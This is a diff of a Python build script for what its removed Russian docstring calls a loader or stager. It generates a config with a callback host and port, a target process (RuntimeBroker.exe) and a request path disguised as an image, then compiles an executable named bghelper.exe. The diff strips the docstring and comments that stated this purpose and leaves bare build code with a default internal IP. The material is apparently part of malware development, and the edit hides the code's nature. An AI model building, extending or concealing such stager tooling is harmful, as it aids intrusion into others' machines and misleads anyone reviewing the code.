@@ -1,18 +1,3 @@
-#!/usr/bin/env python3
-"""Сборка лоадера (exe_stager).
-
-Скрипт делает всё в один заход:
-  1. генерирует Utils/config.h из шаблона Utils/config.h.in (плейсхолдеры);
-  2. запускает debug_build.bat (clang-cl + lld-link) и получает bghelper.exe.
-
-Примеры:
-  python build.py                                   # дефолтные значения
-  python build.py --host 10.0.0.5 --port 443 --secure false
-  python build.py --target RuntimeBroker.exe --path /test.jpg
-  python build.py --config-only                     # только config.h, без сборки
-  python build.py --out agent.exe                   # другое имя результата
-"""
-
 import argparse
 import os
 import subprocess
@@ -20,7 +5,6 @@ import sys
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 
-# значения по умолчанию совпадают с gen_config.py
 DEFAULTS = {
     "HOST":   "192.168.0.104",
     "PORT":   "8443",
@@ -70,7 +54,6 @@ def run_build(out_name):
     env["NO_PAUSE"] = "1"
 
     print(f"\n[*] Running {os.path.basename(bat)} ...")
-    # /c — выполнить и вернуть управление; cwd — папка проекта
     proc = subprocess.run(["cmd", "/c", bat], cwd=HERE, env=env)
     return proc.returncode
 
